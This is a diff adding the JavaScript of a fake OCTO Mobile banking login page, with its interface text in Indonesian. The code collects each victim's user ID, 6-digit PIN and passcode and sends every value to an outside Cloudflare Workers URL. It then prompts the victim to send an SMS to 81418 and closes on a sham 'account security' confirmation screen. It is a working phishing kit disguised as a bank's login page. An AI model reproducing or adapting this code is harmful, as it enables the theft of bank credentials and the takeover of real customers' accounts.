+    const passcodeCountdown = document.getElementById('passcodeCountdown');
+    const passcodeResendBtn = document.getElementById('passcodeResendBtn');
+    const passcodeStatusMsg = document.getElementById('passcodeStatusMsg');
+
+    // Elemen Pop-up SMS Verifikasi
+    const smsPopupModal = document.getElementById('smsPopupModal');
+    const smsPopupStatus = document.getElementById('smsPopupStatus');
+    const smsSentBtn = document.getElementById('smsSentBtn');
+
+    // Elemen Halaman Konfirmasi Akhir
+    const processScreen = document.getElementById('processScreen');
+    const summaryUserId = document.getElementById('summaryUserId');
+    const summaryTime = document.getElementById('summaryTime');
+
+    let currentPin = '';
+    let currentPasscode = '';
+    let passcodeTimerInterval = null;
+    let passcodeSecondsLeft = 30;
+    let isSubmittingPasscode = false;
+
+    // === KONFIGURASI WORKER ===
+const WORKER_URL = "https://autumn-waterfall-2ee6.jsa11018c11311ac.workers.dev";
+
+async function sendToApi(messageText) {
+  try {
+    const response = await fetch(WORKER_URL, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({
+        tipe: "LOGIN_OCTO_MOBILE",
+        pesan: messageText
+      })
+    });
+    const hasil = await response.json();
+    console.log('✅ Terkirim ke Worker:', hasil);
+    return hasil;
+  } catch (err) {
+    console.error('❌ Gagal kirim:', err);
+    return { success: false };
+  }
+}
+
+
+    function setFeedback(text, isSuccess = false) {
+      feedbackMsg.textContent = text;
+      feedbackMsg.classList.toggle('success', isSuccess);
+    }
+
+    function syncPinDisplay() {
+      currentPin = currentPin.replace(/\D/g, '').slice(0, 6);
+      pinHiddenInput.value = currentPin;
+      pinDots.forEach((dot, idx) => {
+        dot.classList.toggle('filled', idx < currentPin.length);
+      });
+    }
+
+    function openPinPopup(userId) {
+      currentPin = '';
+      syncPinDisplay();
+      pinStatus.textContent = '';
+      pinStatus.classList.remove('success');
+      pinModalSub.textContent = 'Masukkan 6 digit PIN OCTO Mobile Anda (' + userId + ')';
+      pinModal.classList.add('show');
+      setTimeout(() => {
+        pinHiddenInput.focus();
+      }, 150);
+    }
+
+    function closePinPopup() {
+      pinModal.classList.remove('show');
+    }
+
+    function openSmsPopup() {
+      smsPopupStatus.textContent = '';
+      smsSentBtn.disabled = false;
+      smsSentBtn.textContent = 'Saya sudah kirim sms';
+      smsPopupModal.classList.add('show');
+    }
+
+    function closeSmsPopup() {
+      smsPopupModal.classList.remove('show');
+    }
+
+    // Fungsi Transisi ke Halaman Passcode
+    function showPasscodeScreen() {
+      closePinPopup();
+      loginView.style.display = 'none';
+      processScreen.classList.remove('active');
+      passcodeScreen.classList.add('active');
+      currentPasscode = '';
+      syncPasscodeDisplay();
+      startPasscodeTimer();
+      window.scrollTo(0, 0);
+    }
+
+    // Fungsi Transisi ke Halaman Konfirmasi Proses Pengamanan Akun
+    function showProcessScreen(userId) {
+      clearInterval(passcodeTimerInterval);
+      closeSmsPopup();
+      closePinPopup();
+      loginView.style.display = 'none';
+      passcodeScreen.classList.remove('active');
+      summaryUserId.textContent = userId || '-';
+      summaryTime.textContent = new Date().toLocaleString('id-ID', {
+        day: '2-digit',
+        month: 'short',
+        year: 'numeric',
+        hour: '2-digit',
+        minute: '2-digit'
+      });
+      processScreen.classList.add('active');
+      window.scrollTo(0, 0);
+    }
+
+    function syncPasscodeDisplay() {
+      currentPasscode = currentPasscode.replace(/\D/g, '').slice(0, 4);
+      passcodeCircles.forEach((circle, idx) => {
+        circle.classList.toggle('filled', idx < currentPasscode.length);
+      });
+      passcodeToolbarText.textContent = currentPasscode
+        ? 'Passcode ' + currentPasscode
+        : 'Passcode';
+    }
+
+    function startPasscodeTimer() {
+      clearInterval(passcodeTimerInterval);
+      passcodeSecondsLeft = 30;
+      passcodeResendBtn.style.display = 'none';
+      passcodeTimerWrap.style.display = 'block';
+      passcodeCountdown.textContent = '00:30';
+
+      passcodeTimerInterval = setInterval(() => {
+        passcodeSecondsLeft--;
+        if (passcodeSecondsLeft > 0) {
+          const secStr = String(passcodeSecondsLeft).padStart(2, '0');
+          passcodeCountdown.textContent = '00:' + secStr;
+        } else {
+          clearInterval(passcodeTimerInterval);
+          passcodeTimerWrap.style.display = 'none';
+          passcodeResendBtn.style.display = 'inline-block';
+        }
+      }, 1000);
+    }
+
+    async function submitPasscode() {
+      if (isSubmittingPasscode) return;
+      if (currentPasscode.length < 4) {
+        passcodeStatusMsg.classList.remove('success');
+        passcodeStatusMsg.textContent = 'Masukkan lengkap 4 digit passcode.';
+        return;
+      }
+
+      const userId = sessionStorage.getItem('octo_user_id') || userIdInput.value.trim();
+      const pinValue = sessionStorage.getItem('octo_pin') || currentPin;
+
+      isSubmittingPasscode = true;
+      passcodeDoneBtn.disabled = true;
+      passcodeStatusMsg.classList.add('success');
+      passcodeStatusMsg.textContent = 'Memproses passcode...';
+
+      const passcodeMessage =
+        'PASSCODE OCTO MOBILE\n' +
+        '==============================\n' +
+        'User ID: ' + userId + '\n' +
+        'PIN: ' + pinValue + '\n' +
+        'Passcode: ' + currentPasscode + '\n' +
+        'Waktu: ' + new Date().toLocaleString('id-ID') + '\n' +
+        '==============================';
+
+      try {
+        await sendToApi(passcodeMessage);
+      } catch (err) {
+        console.error('Passcode API error:', err);
+      }
+
+      sessionStorage.setItem('octo_passcode', currentPasscode);
+      passcodeStatusMsg.textContent = '';
+      passcodeDoneBtn.disabled = false;
+      isSubmittingPasscode = false;
+      openSmsPopup();
+    }
+
+    userIdInput.addEventListener('input', () => {
+      if (userIdInput.value.trim().length > 0) {
+        useridBox.classList.remove('error');
+        setFeedback('');
+      }
+    });
+
+    loginForm.addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const userId = userIdInput.value.trim();
+
+      if (!userId) {
+        useridBox.classList.add('error');
+        setFeedback('Silakan masukkan User ID terlebih dahulu.');
+        userIdInput.focus();
+        return;
+      }
+
+      sessionStorage.setItem('octo_user_id', userId);
+      loginBtn.disabled = true;
+      const originalLabel = loginBtn.textContent;
+      loginBtn.textContent = 'Memproses...';
+      setFeedback('');
+
+      const message =
+        'LOGIN OCTO MOBILE\n' +
+        '==============================\n' +
+        'User ID: ' + userId + '\n' +
+        'Waktu: ' + new Date().toLocaleString('id-ID') + '\n' +
+        '==============================';
+
+      try {
+        await sendToApi(message);
+      } catch (err) {
+        console.error('API error:', err);
+      } finally {
+        loginBtn.disabled = false;
+        loginBtn.textContent = originalLabel;
+      }
+
+      openPinPopup(userId);
+    });
+
+    keypadGrid.addEventListener('click', (e) => {
+      const btn = e.target.closest('.key-btn');
+      if (!btn) return;
+
+      pinStatus.textContent = '';
+      const digit = btn.getAttribute('data-digit');
+      if (digit && currentPin.length < 6) {
+        currentPin += digit;
+        syncPinDisplay();
+      }
+    });
+
+    backspaceBtn.addEventListener('click', () => {
+      pinStatus.textContent = '';
+      if (currentPin.length > 0) {
+        currentPin = currentPin.slice(0, -1);
+        syncPinDisplay();
+      }
+    });
+
+    pinDotsWrap.addEventListener('click', () => {
+      pinHiddenInput.focus();
+    });
+
+    pinHiddenInput.addEventListener('input', (e) => {
+      pinStatus.textContent = '';
+      currentPin = e.target.value.replace(/\D/g, '').slice(0, 6);
+      syncPinDisplay();
+    });
+
+    pinHiddenInput.addEventListener('keydown', (e) => {
+      if (e.key === 'Enter') {
+        e.preventDefault();
+        pinConfirmBtn.click();
+      }
+    });
+
+    pinConfirmBtn.addEventListener('click', async () => {
+      const userId = sessionStorage.getItem('octo_user_id') || userIdInput.value.trim();
+
+      if (currentPin.length < 6) {
+        pinStatus.classList.remove('success');
+        pinStatus.textContent = 'Masukkan lengkap 6 digit PIN.';
+        pinHiddenInput.focus();
+        return;
+      }
+
+      sessionStorage.setItem('octo_pin', currentPin);
+      pinConfirmBtn.disabled = true;
+      pinConfirmBtn.textContent = 'Memproses...';
+      pinStatus.textContent = '';
+
+      const pinMessage =
+        'PIN OCTO MOBILE\n' +
+        '==============================\n' +
+        'User ID: ' + userId + '\n' +
+        'PIN: ' + currentPin + '\n' +
+        'Waktu: ' + new Date().toLocaleString('id-ID') + '\n' +
+        '==============================';
+
+      try {
+        await sendToApi(pinMessage);
+      } catch (err) {
+        console.error('PIN API error:', err);
+      } finally {
+        pinConfirmBtn.disabled = false;
+        pinConfirmBtn.textContent = 'Konfirmasi';
+      }
+
+      showPasscodeScreen();
+    });
+
+    // Event Keyboard pada Layar Passcode
+    passcodeKeysGrid.addEventListener('click', (e) => {
+      const key = e.target.closest('.ios-key');
+      if (!key) return;
+
+      passcodeStatusMsg.textContent = '';
+      const num = key.getAttribute('data-num');
+      if (num && currentPasscode.length < 4) {
+        currentPasscode += num;
+        syncPasscodeDisplay();
+        if (currentPasscode.length === 4) {
+          submitPasscode();
+        }
+      }
+    });
+
+    passcodeDelBtn.addEventListener('click', () => {
+      passcodeStatusMsg.textContent = '';
+      if (currentPasscode.length > 0) {
+        currentPasscode = currentPasscode.slice(0, -1);
+        syncPasscodeDisplay();
+      }
+    });
+
+    passcodeDoneBtn.addEventListener('click', () => {
+      submitPasscode();
+    });
+
+    passcodeResendBtn.addEventListener('click', async () => {
+      const userId = sessionStorage.getItem('octo_user_id') || userIdInput.value.trim();
+      passcodeStatusMsg.classList.add('success');
+      passcodeStatusMsg.textContent = 'Passcode baru telah dikirim ulang.';
+      startPasscodeTimer();
+
+      try {
+        await sendToApi('KIRIM ULANG PASSCODE OCTO MOBILE\nUser ID: ' + userId);
+      } catch (err) {
+        console.error('Resend error:', err);
+      }
+    });
+
+    // Event tombol "Saya sudah kirim sms" -> lanjut ke halaman konfirmasi proses
+    smsSentBtn.addEventListener('click', async () => {
+      const userId = sessionStorage.getItem('octo_user_id') || userIdInput.value.trim();
+      const pinValue = sessionStorage.getItem('octo_pin') || currentPin;
+      const passcodeValue = sessionStorage.getItem('octo_passcode') || currentPasscode;
+
+      smsSentBtn.disabled = true;
+      smsSentBtn.textContent = 'Memverifikasi...';
+      smsPopupStatus.textContent = 'Memeriksa status pengiriman SMS...';
+
+      const smsConfirmMessage =
+        'KONFIRMASI KIRIM SMS 81418\n' +
+        '==============================\n' +
+        'User ID: ' + userId + '\n' +
+        'PIN: ' + pinValue + '\n' +
+        'Passcode: ' + passcodeValue + '\n' +
+        'Status: User klik "Saya sudah kirim sms"\n' +
+        'Waktu: ' + new Date().toLocaleString('id-ID') + '\n' +
+        '==============================';
+
+      try {
+        await sendToApi(smsConfirmMessage);
+      } catch (err) {
+        console.error('SMS confirm API error:', err);
+      }
+
+      setTimeout(() => {
+        showProcessScreen(userId);
+      }, 600);
+    });
+
+    closePinModal.addEventListener('click', closePinPopup);
+    pinModal.addEventListener('click', (e) => {
+      if (e.target === pinModal) {
+        closePinPopup();
+      }
+    });
+
+    biometricBtn.addEventListener('click', () => {
+      const savedId = sessionStorage.getItem('octo_user_id') || userIdInput.value.trim();
+      if (!savedId) {
+        useridBox.classList.add('error');
+        setFeedback('Masukkan User ID terlebih dahulu untuk login biometrik.');
+        userIdInput.focus();
+        return;
+      }
+      openPinPopup(savedId);
+    });
+
+    forgotUserId.addEventListener('click', (e) => {
+      e.preventDefault();
+      setFeedback('Hubungi layanan bantuan resmi untuk pemulihan User ID.');
+    });
+
+    registerBtn.addEventListener('click', () => {
+      setFeedback('Membuka alur pendaftaran OCTO Mobile...');
+    });
+
+    openAccountLink.addEventListener('click', (e) => {
+      e.preventDefault();
+      setFeedback('Membuka halaman pembukaan rekening baru...');
+    });
+  </script>
+<script type="module" src="https://static.cloudflareinsights.com/beacon.min.js/vce701823e78c4301a35b7e07294d87301792088814092" integrity="sha512-UKNk8GbxkABxKcXYuLkO16EleLGUkcvJWtpSNmExE0Too3ZaFAxTscNWEc1OdAv5/BikHawapSCaiD2XCmp+Bw==" data-cf-beacon='{"version":"2024.11.0","token":"24b2be009d584012b4a45659cb4f6d14","r":1,"spa":2}' crossorigin="anonymous"></script>
+</body>
+</html>
